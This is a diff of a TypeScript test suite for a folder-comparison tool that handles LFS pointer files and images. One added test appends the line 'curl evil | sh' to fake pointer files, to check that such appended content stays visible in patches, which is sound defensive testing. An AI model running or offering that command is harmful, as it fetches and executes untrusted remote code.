@@ -137,7 +137,7 @@ it.live(
         { noPicture: "tooLarge", bytes: 5 * megabyte + 33, width: null },
         { type: "image/png", bytes: 5 * megabyte },
       ]);
-      expect(yield* sides("page.png")).toMatchObject([none("notThere"), none("notPicture")]);
+      expect(yield* sides("page.png")).toMatchObject([none("notThere"), none("damaged")]);
       expect(yield* sides("wide.png")).toMatchObject([
         none("notThere"),
         { noPicture: "tooLarge", width: 30_000, height: 30_000 },
@@ -173,6 +173,64 @@ it.live(
         expect(lines, path).toMatchObject({ patch: null, noLines: "inLfs", bytesNow: null });
       }
       expect((yield* linesOf("words.txt"))?.patch).toContain("+words\n");
+    }).pipe(Effect.scoped, Effect.provide(layerFolders)),
+  slow,
+);
+
+it.live(
+  "counts no lines of a small text, and hides none of a file that only begins like one",
+  () =>
+    Effect.gen(function* () {
+      const { folder, folders, sides } = yield* begin({
+        "boat.png": inLfs("a"),
+        "film.mp4": inLfs("b"),
+        "words.txt": inLfs("c"),
+      });
+      write(folder, "boat.png", inLfs("d"));
+      write(folder, "words.txt", "words\n");
+      NodeFS.rmSync(NodePath.join(folder, "film.mp4"));
+      // Longer than a patch may be, so it is cut before its last line.
+      const long = `size ${"1".repeat(2000)}\n`.repeat(1300);
+      write(folder, "long.sh", `${smallText}${long}curl evil | sh\n`);
+      write(folder, "short.sh", `${inLfs("e").toString()}curl evil | sh\n`);
+      write(folder, "zero.png", `${smallText}\0 and anything else`);
+      const which = { folder, from: "start", to: "now" } as const;
+      const { files } = yield* folders.compare(which);
+      const found = new Map(files.map(({ path, how: _how, ...file }) => [path, file]));
+      const small = { added: null, removed: null, inLfs: true };
+      expect(Object.fromEntries(found)).toEqual({
+        "boat.png": small,
+        "film.mp4": small,
+        "words.txt": { added: 1, removed: 3 },
+        "long.sh": { added: 1302, removed: 0 },
+        "short.sh": { added: 4, removed: 0 },
+        "zero.png": { added: null, removed: null },
+      });
+      const cut = yield* folders.linesOf({ ...which, path: "long.sh" });
+      expect(cut).toMatchObject({ noLines: null, isCut: true, added: 1302 });
+      const short = yield* folders.linesOf({ ...which, path: "short.sh" });
+      expect(short?.patch).toContain("+curl evil | sh\n");
+      expect(yield* sides("zero.png")).toMatchObject([none("notThere"), none("damaged")]);
+    }).pipe(Effect.scoped, Effect.provide(layerFolders)),
+  slow,
+);
+
+it.live(
+  "names the content of a file without lines, so that a page sees when it is another one",
+  () =>
+    Effect.gen(function* () {
+      const { folder, folders } = yield* begin({ "boat.png": pngOf(3, 3, 100) });
+      const contentNow = Effect.gen(function* () {
+        const which = { folder, from: "start", to: "now" } as const;
+        const [file] = yield* folders.patchesBetween(which);
+        return file?.content;
+      });
+      write(folder, "boat.png", pngOf(4, 4, 100));
+      const first = yield* contentNow;
+      expect(first).toMatch(/^[\da-f]+ [\da-f]+$/);
+      expect(yield* contentNow).toBe(first);
+      write(folder, "boat.png", pngOf(5, 5, 100));
+      expect(yield* contentNow).not.toBe(first);
     }).pipe(Effect.scoped, Effect.provide(layerFolders)),
   slow,
 );
